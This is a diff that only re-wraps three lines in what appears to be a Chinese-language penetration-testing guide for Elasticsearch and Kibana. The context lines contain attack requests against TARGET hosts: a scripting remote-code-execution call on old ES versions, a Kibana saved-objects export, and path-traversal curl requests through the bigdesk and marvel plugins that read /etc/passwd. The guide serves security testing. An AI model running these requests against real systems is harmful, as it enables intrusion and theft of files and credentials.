@@ -446,7 +446,8 @@ curl -X POST http://TARGET:9200/_search?pretty \
   }'
 ```
 
-**攻击效果**: 在 ES 服务器上以 elasticsearch 用户权限执行任意系统命令。影响范围仅限旧版本（< 1.4.3），现代版本已完全移除 MVEL 和不安全的 Groovy 脚本支持。
+**攻击效果**: 在 ES 服务器上以 elasticsearch 用户权限执行任意系统命令。影响范围仅限旧版本（< 1.4.3），现代版本已完全移除
+MVEL 和不安全的 Groovy 脚本支持。
 
 ---
 
@@ -862,7 +863,8 @@ curl -X POST http://TARGET:5601/api/saved_objects/_export \
 # 通过 Kibana 发起服务端请求到内部服务
 ```
 
-**关键判断**: Kibana 暴露等同于 ES 完全暴露（Kibana 是 ES 的前端），且额外提供了 saved objects、dashboard 等敏感信息。旧版本 Kibana 存在 RCE 漏洞（如 Timelion 原型污染）。
+**关键判断**: Kibana 暴露等同于 ES 完全暴露（Kibana 是 ES 的前端），且额外提供了 saved objects、dashboard
+等敏感信息。旧版本 Kibana 存在 RCE 漏洞（如 Timelion 原型污染）。
 
 ---
 
@@ -894,4 +896,5 @@ curl http://TARGET:9200/_plugin/bigdesk/../../../../../../etc/passwd
 curl http://TARGET:9200/_plugin/marvel/../../../../../../etc/passwd
 ```
 
-**攻击效果**: 读取 ES 服务器上的任意文件，可获取系统凭证、ES 配置（含可能的认证信息）、其他服务配置等。仅影响 ES < 1.4.3 且安装了 site plugin 的环境。
+**攻击效果**: 读取 ES 服务器上的任意文件，可获取系统凭证、ES 配置（含可能的认证信息）、其他服务配置等。仅影响 ES < 1.4.3 且安装了
+site plugin 的环境。
